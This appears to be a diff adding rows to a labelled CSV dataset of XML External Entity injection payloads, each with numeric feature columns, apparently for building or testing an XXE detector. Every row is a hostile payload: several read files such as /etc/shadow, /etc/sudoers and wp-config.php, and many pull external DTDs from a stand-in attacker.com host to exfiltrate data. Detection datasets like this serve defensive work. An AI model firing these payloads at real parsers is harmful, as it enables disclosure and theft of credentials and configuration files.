+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/c:/windows/system32/windowspowershell/v1.0/powershell.exe"">]><payload>&xxe;</payload>",1,1,1,1,0,0,188,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % dtd SYSTEM ""http://attacker.com/blind3.dtd"">%dtd;%exfiltrate_data;]><body>test</body>",1,1,1,1,0,1,132,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///etc/ssh/sshd_config"">]><ssh>&xxe;</ssh>",1,1,1,1,0,0,105,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM ""http://attacker.com/param5.dtd"">%xxe;%b;]><response>&c;</response>",1,1,1,1,0,1,142,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""ftp://attacker.com:2121/evil.dtd"">]><payload>&xxe;</payload>",1,1,1,1,0,0,118,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/var/www/html/wp-config.php"">]><wordpress>&xxe;</wordpress>",1,1,1,1,0,0,165,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe PUBLIC ""-//W3C//DTD SVG 1.1//EN"" ""http://attacker.com/malicious.dtd"">]><svg>&xxe;</svg>",1,1,1,0,0,0,137,1,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///c:/users/admin/documents/private.txt"">]><data>&xxe;</data>",1,1,1,1,0,0,141,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""http://attacker.com:443/steal2.dtd""><!ENTITY yye SYSTEM ""file:///etc/shadow"">]><root>&xxe;&yye;</root>",1,1,1,1,0,0,160,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a SYSTEM ""http://attacker.com/dtd3.dtd"">%a;<!ENTITY % b SYSTEM ""http://attacker.com/dtd4.dtd"">%b;%c;]><body>&d;</body>",1,1,1,1,0,1,165,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///proc/mounts"">]><system>&xxe;</system>",1,1,1,1,0,0,103,1,1,1
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/etc/apache2/conf-available/ssl.conf"">]><server>&xxe;</server>",1,1,1,1,0,0,185,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe PUBLIC ""-//ATTACK//DTD EVIL2//EN"" ""http://attacker.com/evil2.dtd"">]><root>&xxe;</root>",1,1,1,0,0,0,136,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % xxe ""<!ENTITY yye SYSTEM 'file:///var/log/mysql/error.log'>"">%xxe;]><log>&yye;</log>",1,1,1,1,0,1,131,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""http://attacker.com:8080/steal3?data=%file%"">]><payload>&xxe;</payload>",1,1,1,1,0,0,129,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///c:/xampp/php/php.ini"">]><php>&xxe;</php>",1,1,1,1,0,0,122,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/etc/passwd""><!ENTITY yye SYSTEM ""file:///etc/group"">]><data>&xxe;&yye;</data>",1,1,1,1,0,0,185,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % dtd SYSTEM ""http://attacker.com/nested3.dtd"">%dtd;<!ENTITY xxe SYSTEM ""file:///proc/cmdline"">]><system>&xxe;</system>",1,1,1,1,0,1,164,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe PUBLIC ""-//W3C//DTD XHTML 1.1//EN"" ""http://attacker.com/malicious3.dtd"">]><html>&xxe;</html>",1,1,1,0,0,0,142,1,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/nginx/nginx.conf"">]><server>&xxe;</server>",1,1,1,1,0,0,129,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY % xxe SYSTEM ""http://attacker.com/param6.dtd"">%xxe;%b;%c;%d;%e;]><response>&f;</response>",1,1,1,1,0,1,135,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""ftp://attacker.com/evil3.dtd"">]><payload>&xxe;</payload>",1,1,1,1,0,0,113,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/var/www/html/database.php"">]><db>&xxe;</db>",1,1,1,1,0,0,146,1,1,1
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><!DOCTYPE foo [<!ENTITY xxe PUBLIC ""-//ATTACK//DTD STEAL2//EN"" ""file:///c:/windows/system32/config/system"">]><config>&xxe;</config>",1,1,1,1,0,0,175,1,0,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""http://attacker.com/steal4.dtd""><!ENTITY yye SYSTEM ""file:///proc/self/status"">]><data>&xxe;&yye;</data>",1,1,1,1,0,0,162,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a ""<!ENTITY b SYSTEM 'http://attacker.com/dtd5.dtd'>"">%a;<!ENTITY c SYSTEM 'file:///etc/hosts'>]><data>&b;&c;</data>",1,1,1,1,0,1,163,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/c:/program files/mysql/my.ini"">]><db>&xxe;</db>",1,1,1,1,0,0,155,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM ""http://attacker.com/blind4.dtd"">%dtd;%exfil;]><body>blind</body>",1,1,1,1,0,1,140,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""file:///var/log/nginx/access.log"">]><log>&xxe;</log>",1,1,1,1,0,0,110,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe PUBLIC ""-//W3C//DTD XML Schema 1.0//EN"" ""http://attacker.com/malicious4.dtd"">]><schema>&xxe;</schema>",1,1,1,0,0,0,150,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY % xxe SYSTEM ""http://attacker.com/param7.dtd"">%xxe;]><response>&secret2;</response>",1,1,1,1,0,1,129,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///c:/users/public/downloads/malicious.txt"">]><payload>&xxe;</payload>",1,1,1,1,0,0,150,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""http://attacker.com:8000/steal5?data=%file%"">]><request>&xxe;</request>",1,1,1,1,0,0,129,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/var/www/html/secret.php"">]><data>&xxe;</data>",1,1,1,1,0,0,147,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe PUBLIC ""-//ATTACK//DTD EVIL3//EN"" ""http://attacker.com/evil3.dtd"">]><root>&xxe;</root>",1,1,1,0,0,0,136,1,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/sudoers"">]><system>&xxe;</system>",1,1,1,1,0,0,124,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY % a SYSTEM ""http://attacker.com/dtd6.dtd"">%a;%b;%c;]><body>&d;</body>",1,1,1,1,0,1,115,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""ftp://attacker.com:21/evil4.dtd"">]><payload>&xxe;</payload>",1,1,1,1,0,0,116,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/proc/self/maps"">]><system>&xxe;</system>",1,1,1,1,0,0,148,1,1,1
